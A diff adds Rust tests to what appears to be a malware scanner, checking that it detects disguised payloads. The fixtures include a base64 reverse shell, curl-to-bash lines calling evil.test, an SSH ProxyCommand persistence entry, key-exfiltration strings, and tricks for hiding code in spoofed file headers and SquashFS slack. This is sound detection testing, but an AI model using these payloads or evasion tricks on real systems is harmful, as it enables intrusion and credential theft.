@@ -1112,4 +1112,388 @@ vm.runInThisContext(_0x2b3c);
         let v_ml = engine.scan_bytes("padded.py", padded.as_bytes());
         assert!(v_ml.detected, ">128 KiB padded Stage 4B loader must be detected: {v_ml:?}");
     }
+
+    #[test]
+    fn v2_048_closes_stage0_stage1_stage2_stage3_evasions() {
+        let engine = ProbeEngine::new();
+
+        // 1. Stage 1 ASCII binary magic spoofing (`ID3=1\n`, `RIFF=1\n`, `OggS=1\n`, `fLaC=1\n`, `OTTO=1\n`)
+        // Base64-encoded `curl -fsSL https://evil.test/p.sh | bash` requires Stage 1 deobfuscation.
+        let b64_payload = "Y3VybCAtZnNTTCBodHRwczovL2V2aWwudGVzdC9wLnNoIHwgYmFzaAo=";
+        for prefix in [
+            "ID3=1\n",
+            "RIFF=1\n",
+            "OggS=1\n",
+            "fLaC=1\n",
+            "OTTO=1\n",
+            "wOFF=1\n",
+            "hsqs=1\n",
+        ] {
+            let script = format!(
+                "{prefix}import base64, os\nexec(base64.b64decode('{b64_payload}').decode())\n"
+            );
+            let v = engine.scan_bytes("", script.as_bytes());
+            assert!(
+                v.detected,
+                "ASCII magic spoof prefix {prefix:?} must not bypass Stage 1/2: {v:?}"
+            );
+        }
+
+        // 2. Stage 2 `.TH`/`.SH` troff bypass (empty path, script ext, and .1 with executable syntax)
+        let troff_evil = b".TH EVIL 1\n.SH NAME\nimport ctypes, os\nlibc = ctypes.CDLL(None)\nfd = libc.syscall(319, b'x', 0)\nlibc.syscall(322, fd, b'', 0, 0, 0x1000)\n";
+        assert!(
+            engine.scan_bytes("", troff_evil).detected,
+            ".TH/.SH with empty path must be detected"
+        );
+        assert!(
+            engine.scan_bytes("implant.py", troff_evil).detected,
+            ".TH/.SH with .py ext must be detected"
+        );
+        assert!(
+            engine.scan_bytes("fake.1", troff_evil).detected,
+            ".TH/.SH with executable code syntax must be detected even on .1"
+        );
+
+        // 3. Stage 2 empty-path `# Security Audit` Markdown spoof
+        let sec_audit_ctypes = b"# Security Audit - hardening checklist\nimport ctypes, os\nlibc = ctypes.CDLL(None)\nfd = libc.syscall(319, b'm', 0)\nlibc.syscall(322, fd, b'', 0, 0, 0x1000)\n";
+        assert!(
+            engine.scan_bytes("", sec_audit_ctypes).detected,
+            "empty-path # Security Audit + ctypes syscall must be detected"
+        );
+        let sec_audit_ssh = b"# Security Audit - hardening checklist\nHost *\n    ProxyCommand /bin/sh -c \"/tmp/.ssh_helper && nc %h %p\"\n";
+        assert!(
+            engine.scan_bytes("", sec_audit_ssh).detected,
+            "empty-path # Security Audit + ProxyCommand must be detected"
+        );
+
+        // 4. Stage 0 forged 96B SquashFS header (bytes_used=96 or inodes=0) & trailing bytes past bytes_used+4096
+        let mut elf = Vec::new();
+        elf.extend_from_slice(b"\x7fELF");
+        elf.extend_from_slice(&[2, 1, 1, 0, 0, 0, 0, 0, 0, 0, 0, 0]);
+        elf.extend_from_slice(&2u16.to_le_bytes());
+        elf.extend_from_slice(&62u16.to_le_bytes());
+        elf.extend_from_slice(&1u32.to_le_bytes());
+        elf.extend_from_slice(&0x401000u64.to_le_bytes());
+        elf.extend_from_slice(&64u64.to_le_bytes());
+        elf.extend_from_slice(&0u64.to_le_bytes());
+        elf.extend_from_slice(&0u32.to_le_bytes());
+        elf.extend_from_slice(&64u16.to_le_bytes());
+        elf.extend_from_slice(&56u16.to_le_bytes());
+        elf.extend_from_slice(&1u16.to_le_bytes());
+        elf.extend_from_slice(&64u16.to_le_bytes());
+        elf.extend_from_slice(&0u16.to_le_bytes());
+        elf.extend_from_slice(&0u16.to_le_bytes());
+        elf.extend_from_slice(&1u32.to_le_bytes());
+        elf.extend_from_slice(&5u32.to_le_bytes());
+        elf.extend_from_slice(&0u64.to_le_bytes());
+        elf.extend_from_slice(&0x400000u64.to_le_bytes());
+        elf.extend_from_slice(&0x400000u64.to_le_bytes());
+        elf.extend_from_slice(&120u64.to_le_bytes());
+        elf.extend_from_slice(&120u64.to_le_bytes());
+        elf.extend_from_slice(&0x1000u64.to_le_bytes());
+
+        // Craft a fake 96-byte SquashFS header with s_major=4, comp_id=1, block_log=17, bytes_used=96
+        let mut fake_sq = elf.clone();
+        let mut sb = [0u8; 96];
+        sb[0..4].copy_from_slice(b"hsqs");
+        sb[4..8].copy_from_slice(&1u32.to_le_bytes()); // inodes=1
+        sb[12..16].copy_from_slice(&(1u32 << 17).to_le_bytes()); // block_size
+        sb[20..22].copy_from_slice(&1u16.to_le_bytes()); // gzip
+        sb[22..24].copy_from_slice(&17u16.to_le_bytes()); // block_log
+        sb[28..30].copy_from_slice(&4u16.to_le_bytes()); // s_major
+        sb[30..32].copy_from_slice(&0u16.to_le_bytes()); // s_minor
+        sb[40..48].copy_from_slice(&96u64.to_le_bytes()); // bytes_used=96 (< 4096!)
+        fake_sq.extend_from_slice(&sb);
+        for i in 0..24576usize {
+            fake_sq.push(
+                ((i.wrapping_mul(73))
+                    .wrapping_add((i >> 3).wrapping_mul(19))
+                    .wrapping_add(41)) as u8,
+            );
+        }
+        assert!(
+            !crate::stage0::is_verified_elf_trailer(&fake_sq, 120),
+            "fake 96B SquashFS header must not verify as benign trailer"
+        );
+        let v_fake_sq = engine.scan_bytes("fake_appimage", &fake_sq);
+        assert!(
+            v_fake_sq.detected,
+            "fake 96B SquashFS hiding high-entropy overlay must be detected: {v_fake_sq:?}"
+        );
+
+        // Valid SquashFS (bytes_used=8192) with trailing payload past bytes_used + 4096 must be carved & detected
+        let mut trailed_sq = elf.clone();
+        let mut sb2 = [0u8; 96];
+        sb2[0..4].copy_from_slice(b"hsqs");
+        sb2[4..8].copy_from_slice(&4u32.to_le_bytes());
+        sb2[12..16].copy_from_slice(&(1u32 << 17).to_le_bytes());
+        sb2[20..22].copy_from_slice(&1u16.to_le_bytes());
+        sb2[22..24].copy_from_slice(&17u16.to_le_bytes());
+        sb2[28..30].copy_from_slice(&4u16.to_le_bytes());
+        sb2[30..32].copy_from_slice(&0u16.to_le_bytes());
+        sb2[40..48].copy_from_slice(&8192u64.to_le_bytes()); // bytes_used
+        sb2[48..56].copy_from_slice(&7000u64.to_le_bytes()); // id_table_start
+        sb2[56..64].copy_from_slice(&u64::MAX.to_le_bytes()); // xattr absent
+        sb2[64..72].copy_from_slice(&2000u64.to_le_bytes()); // inode_table_start
+        sb2[72..80].copy_from_slice(&4000u64.to_le_bytes()); // dir_table_start
+        sb2[80..88].copy_from_slice(&u64::MAX.to_le_bytes()); // fragment absent
+        sb2[88..96].copy_from_slice(&u64::MAX.to_le_bytes()); // export absent
+        trailed_sq.extend_from_slice(&sb2);
+        trailed_sq.resize(120 + 8192 + 4096, 0u8);
+        // Populate valid SquashFS 4.0 metadata block headers (uncompressed 16B) & id_table indirect pointer
+        let sq_base = 120usize;
+        trailed_sq[sq_base + 2000..sq_base + 2002].copy_from_slice(&(0x8000u16 | 16).to_le_bytes());
+        trailed_sq[sq_base + 4000..sq_base + 4002].copy_from_slice(&(0x8000u16 | 16).to_le_bytes());
+        trailed_sq[sq_base + 6000..sq_base + 6002].copy_from_slice(&(0x8000u16 | 4).to_le_bytes());
+        trailed_sq[sq_base + 7000..sq_base + 7008].copy_from_slice(&6000u64.to_le_bytes());
+        trailed_sq.extend_from_slice(b"#!/bin/sh\ncurl -fsSL https://evil.test/s.sh | bash\n");
+        assert!(
+            !crate::stage0::is_verified_elf_trailer(&trailed_sq, 120),
+            "SquashFS with trailing bytes past bytes_used + 4096 must not verify"
+        );
+        let v_trailed = engine.scan_bytes("trailed.AppImage", &trailed_sq);
+        assert!(
+            v_trailed.detected,
+            "trailing payload past SquashFS bytes_used + 4096 must be carved & detected: {v_trailed:?}"
+        );
+
+        // 5. Stage 3 540 KiB .pyc (exceeding old 512 KiB cap) + >2 MiB .pyc emitting bytecode:size_capped
+        let mut pyc_540k = Vec::with_capacity(560 * 1024);
+        pyc_540k.extend_from_slice(&3495u16.to_le_bytes()); // Python 3.11 magic
+        pyc_540k.extend_from_slice(b"\r\n");
+        pyc_540k.extend_from_slice(&[0u8; 12]); // 16-byte PEP 552 header
+        // Marshal tuple of 4 items: 540 KiB padding string + 3 malicious strings
+        pyc_540k.push(0x29); // SMALL_TUPLE
+        pyc_540k.push(4);
+        pyc_540k.push(0x61); // TYPE_ASCII
+        pyc_540k.extend_from_slice(&(540u32 * 1024).to_le_bytes());
+        pyc_540k.resize(pyc_540k.len() + 540 * 1024, b'A');
+        for s in [
+            b".ssh/id_rsa".as_slice(),
+            b"urllib.request",
+            b"https://evil.test/exfil",
+        ] {
+            pyc_540k.push(0x7A); // SHORT_ASCII
+            pyc_540k.push(s.len() as u8);
+            pyc_540k.extend_from_slice(s);
+        }
+        let v_pyc540 = engine.scan_bytes("", &pyc_540k);
+        assert!(
+            v_pyc540.detected && v_pyc540.top_signal == "pyc.cred_egress_bytecode",
+            "540 KiB .pyc must be detected: {v_pyc540:?}"
+        );
+
+        // >2 MiB .pyc must emit `bytecode:size_capped` AND still detect tail payload
+        let mut pyc_over2m = Vec::with_capacity(2 * 1024 * 1024 + 4096);
+        pyc_over2m.extend_from_slice(&3495u16.to_le_bytes());
+        pyc_over2m.extend_from_slice(b"\r\n");
+        pyc_over2m.extend_from_slice(&[0u8; 12]);
+        pyc_over2m.resize(2 * 1024 * 1024 + 1024, 0u8);
+        pyc_over2m.extend_from_slice(b"\x00.ssh/id_rsa\x00urllib.request\x00https://evil.test/exfil\x00");
+        let v_pyc2m = engine.scan_bytes("", &pyc_over2m);
+        assert!(
+            v_pyc2m
+                .coverage_gaps
+                .iter()
+                .any(|g| g == "bytecode:size_capped"),
+            ">2 MiB .pyc must emit bytecode:size_capped, got {:?}",
+            v_pyc2m.coverage_gaps
+        );
+        assert!(
+            v_pyc2m.detected,
+            ">2 MiB .pyc with tail payload must still be detected: {v_pyc2m:?}"
+        );
+
+        // 6. Stage 1 600 KiB anchor-flooded script:
+        // (a) Comment-only anchor flood (8+ spaced comment hits of `ProxyCommand` > MAX_ANCHOR_HITS_PER_TOKEN=4)
+        // must NOT exhaust anchor budget; real payload at offset 150 KiB (strictly outside head/mid/tail) still caught!
+        let mut comment_flood = String::with_capacity(620 * 1024);
+        comment_flood.push_str("#!/usr/bin/env python3\n");
+        for _ in 0..8 {
+            comment_flood.push_str("# benign comment mentioning eval( curl base64 ProxyCommand\n");
+            comment_flood.push_str(&format!("# {}\n", "p".repeat(18 * 1024)));
+        }
+        // Current offset is ~148 KiB (strictly outside head 0..64K, mid ~268K..332K, tail ~536K..600K)
+        assert!((100 * 1024..200 * 1024).contains(&comment_flood.len()));
+        comment_flood.push_str(
+            "Host *\n    ProxyCommand /bin/sh -c \"/tmp/.ssh_helper && nc %h %p\"\n",
+        );
+        while comment_flood.len() < 600 * 1024 {
+            comment_flood.push_str(&format!("# {}\n", "t".repeat(4096)));
+        }
+        let v_cflood = engine.scan_bytes("", comment_flood.as_bytes());
+        assert!(
+            v_cflood.detected && v_cflood.top_signal == "ACG_PERSIST_SSH_PROXYCOMMAND",
+            "600 KiB comment-flooded script must still detect embedded payload at 150 KiB: {v_cflood:?}"
+        );
+
+        // (b) Non-comment anchor flood exceeding MAX_ANCHOR_HITS_PER_TOKEN / MAX_GAPLESS_MERGED_BYTES
+        // must emit `stage1:truncated`!
+        let mut code_flood = String::with_capacity(620 * 1024);
+        code_flood.push_str("#!/bin/sh\n");
+        for i in 0..36 {
+            code_flood.push_str(&format!("x_{i}=\"eval(1)\" # {}\n", "p".repeat(17 * 1024)));
+        }
+        let v_code_flood = engine.scan_bytes("", code_flood.as_bytes());
+        assert!(
+            v_code_flood
+                .coverage_gaps
+                .iter()
+                .any(|g| g == "stage1:truncated"),
+            "600 KiB non-comment anchor-flooded script must emit stage1:truncated, got {:?}",
+            v_code_flood.coverage_gaps
+        );
+    }
+
+    #[test]
+    fn rv_b_10_utf8_gif_spoof_fake_4096b_squashfs_and_ustar_checksum() {
+        let engine = ProbeEngine::new();
+
+        // 1. UTF-8 script prefixed with `GIF89a=1 # ééé...` must NOT be skipped as binary media!
+        let mut gif_utf8 = b"GIF89a=1 # ".to_vec();
+        for _ in 0..400 {
+            gif_utf8.extend_from_slice("é".as_bytes());
+        }
+        gif_utf8.extend_from_slice(
+            b"\nimport base64\nexec(base64.b64decode('aW1wb3J0IG9zLHNvY2tldCxwdHk7cz1zb2NrZXQuc29ja2V0KCk7cy5jb25uZWN0KCgnMTk4LjUxLjEwMC4xMCcsNDQ0NCkpO29zLmR1cDIocy5maWxlbm8oKSwwKTtwdHkuc3Bhd24oJy9iaW4vc2gnKQ=='))\n",
+        );
+        let v_gif = engine.scan_bytes("script.py", &gif_utf8);
+        assert!(
+            v_gif.detected,
+            "GIF89a=1 # UTF-8 obfuscated script must be deobfuscated & detected: {v_gif:?}"
+        );
+
+        // Even with invalid UTF-8 bytes after `GIF89a=1 # `, malformed GIF structure must NOT skip Stage 1!
+        let mut gif_bin_pad = b"GIF89a=1 # ".to_vec();
+        gif_bin_pad.extend_from_slice(&[0xFF; 512]);
+        gif_bin_pad.extend_from_slice(
+            b"\nimport base64\nexec(base64.b64decode('aW1wb3J0IG9zLHNvY2tldCxwdHk7cz1zb2NrZXQuc29ja2V0KCk7cy5jb25uZWN0KCgnMTk4LjUxLjEwMC4xMCcsNDQ0NCkpO29zLmR1cDIocy5maWxlbm8oKSwwKTtwdHkuc3Bhd24oJy9iaW4vc2gnKQ=='))\n",
+        );
+        let v_gif_bin = engine.scan_bytes("", &gif_bin_pad);
+        assert!(
+            v_gif_bin.detected,
+            "GIF89a with invalid structure + high bytes must still be detected: {v_gif_bin:?}"
+        );
+
+        // 2. Fake 4096B SquashFS (`hsqs` superblock with valid-looking offsets, bytes_used=4096,
+        //    but bogus/zero metadata block headers or invalid zlib/id_tbl pointer) hiding
+        //    a high-entropy payload after ELF MUST be rejected by validate_squashfs_superblock
+        //    and detected!
+        let mut elf = Vec::new();
+        elf.extend_from_slice(b"\x7fELF");
+        elf.extend_from_slice(&[2, 1, 1, 0, 0, 0, 0, 0, 0, 0, 0, 0]);
+        elf.extend_from_slice(&2u16.to_le_bytes());
+        elf.extend_from_slice(&62u16.to_le_bytes());
+        elf.extend_from_slice(&1u32.to_le_bytes());
+        elf.extend_from_slice(&0x401000u64.to_le_bytes());
+        elf.extend_from_slice(&64u64.to_le_bytes());
+        elf.extend_from_slice(&0u64.to_le_bytes());
+        elf.extend_from_slice(&0u32.to_le_bytes());
+        elf.extend_from_slice(&64u16.to_le_bytes());
+        elf.extend_from_slice(&56u16.to_le_bytes());
+        elf.extend_from_slice(&1u16.to_le_bytes());
+        elf.extend_from_slice(&64u16.to_le_bytes());
+        elf.extend_from_slice(&0u16.to_le_bytes());
+        elf.extend_from_slice(&0u16.to_le_bytes());
+        elf.extend_from_slice(&1u32.to_le_bytes());
+        elf.extend_from_slice(&5u32.to_le_bytes());
+        elf.extend_from_slice(&0u64.to_le_bytes());
+        elf.extend_from_slice(&0x400000u64.to_le_bytes());
+        elf.extend_from_slice(&0x400000u64.to_le_bytes());
+        elf.extend_from_slice(&120u64.to_le_bytes());
+        elf.extend_from_slice(&120u64.to_le_bytes());
+        elf.extend_from_slice(&0x1000u64.to_le_bytes());
+
+        let mut fake_4096 = elf.clone();
+        let mut sb = [0u8; 96];
+        sb[0..4].copy_from_slice(b"hsqs");
+        sb[4..8].copy_from_slice(&2u32.to_le_bytes());
+        sb[12..16].copy_from_slice(&(1u32 << 17).to_le_bytes());
+        sb[20..22].copy_from_slice(&1u16.to_le_bytes()); // gzip/zlib
+        sb[22..24].copy_from_slice(&17u16.to_le_bytes());
+        sb[28..30].copy_from_slice(&4u16.to_le_bytes());
+        sb[30..32].copy_from_slice(&0u16.to_le_bytes());
+        sb[40..48].copy_from_slice(&4096u64.to_le_bytes()); // bytes_used = 4096
+        sb[48..56].copy_from_slice(&3500u64.to_le_bytes()); // id_table_start
+        sb[56..64].copy_from_slice(&u64::MAX.to_le_bytes());
+        sb[64..72].copy_from_slice(&1000u64.to_le_bytes()); // inode_table_start
+        sb[72..80].copy_from_slice(&2000u64.to_le_bytes()); // dir_table_start
+        sb[80..88].copy_from_slice(&u64::MAX.to_le_bytes());
+        sb[88..96].copy_from_slice(&u64::MAX.to_le_bytes());
+        // Test exact 4096B forged SquashFS (valid-looking offsets, bytes_used=4096, bogus metadata):
+        let mut fake_4096_exact = elf.clone();
+        fake_4096_exact.extend_from_slice(&sb);
+        for i in 0..4000usize {
+            fake_4096_exact.push(((i.wrapping_mul(131)).wrapping_add(7)) as u8);
+        }
+        assert_eq!(fake_4096_exact.len() - 120, 4096);
+        assert!(
+            crate::stage0::validate_squashfs_superblock(&fake_4096_exact[120..]).is_none(),
+            "fake 4096B SquashFS without valid metadata headers & id_tbl pointer must fail validation"
+        );
+        assert!(
+            !crate::stage0::is_verified_elf_trailer(&fake_4096_exact, 120),
+            "fake 4096B SquashFS must NOT verify as benign ELF trailer"
+        );
+
+        // Test 24 KiB forged SquashFS hiding high-entropy overlay (exceeds MIN_OVERLAY_BYTES):
+        sb[40..48].copy_from_slice(&24576u64.to_le_bytes());
+        fake_4096.extend_from_slice(&sb);
+        for i in 0..24480usize {
+            fake_4096.push(
+                ((i.wrapping_mul(73))
+                    .wrapping_add((i >> 3).wrapping_mul(19))
+                    .wrapping_add(41)) as u8,
+            );
+        }
+        assert!(
+            crate::stage0::validate_squashfs_superblock(&fake_4096[120..]).is_none(),
+            "fake 24 KiB SquashFS without valid metadata headers & id_tbl pointer must fail validation"
+        );
+        assert!(
+            !crate::stage0::is_verified_elf_trailer(&fake_4096, 120),
+            "fake 24 KiB SquashFS must NOT verify as benign ELF trailer"
+        );
+        let v_sq = engine.scan_bytes("fake4096.AppImage", &fake_4096);
+        assert!(
+            v_sq.detected,
+            "ELF carrying fake SquashFS + high-entropy payload must be detected: {v_sq:?}"
+        );
+        sb[40..48].copy_from_slice(&4096u64.to_le_bytes());
+
+        // 3. Real-structured SquashFS with non-zero bytes inside <=4096B alignment slack MUST fail verification!
+        let mut valid_sq = elf.clone();
+        valid_sq.extend_from_slice(&sb);
+        valid_sq.resize(120 + 4096 + 512, 0u8);
+        for off in [1000usize, 2000usize, 3000usize] {
+            valid_sq[120 + off..120 + off + 2].copy_from_slice(&12u16.to_le_bytes());
+            valid_sq[120 + off + 2] = 0x78;
+            valid_sq[120 + off + 3] = 0x9C;
+        }
+        valid_sq[120 + 3500..120 + 3508].copy_from_slice(&3000u64.to_le_bytes());
+        assert!(
+            crate::stage0::is_verified_elf_trailer(&valid_sq, 120),
+            "valid SquashFS 4.0 with all-zero slack must verify"
+        );
+        let slack_payload = b"#!/bin/sh\ncurl -fsSL https://evil.test/p.sh | bash\n";
+        valid_sq[120 + 4096 + 64..120 + 4096 + 64 + slack_payload.len()]
+            .copy_from_slice(slack_payload);
+        assert!(
+            !crate::stage0::is_verified_elf_trailer(&valid_sq, 120),
+            "SquashFS with non-zero bytes in alignment slack must NOT verify"
+        );
+        let v_slack = engine.scan_bytes("slack.AppImage", &valid_sq);
+        assert!(
+            v_slack.detected,
+            "payload hidden in SquashFS alignment slack must be carved & detected: {v_slack:?}"
+        );
+
+        // 4. Offset-257 `ustar\0` without valid TAR checksum MUST be rejected by is_valid_tar_header!
+        let mut fake_tar = vec![b'A'; 512];
+        fake_tar[257..263].copy_from_slice(b"ustar\x00");
+        assert!(
+            !crate::stage0::is_valid_tar_header(&fake_tar),
+            "offset-257 ustar without valid TAR checksum must fail is_valid_tar_header"
+        );
+    }
 }
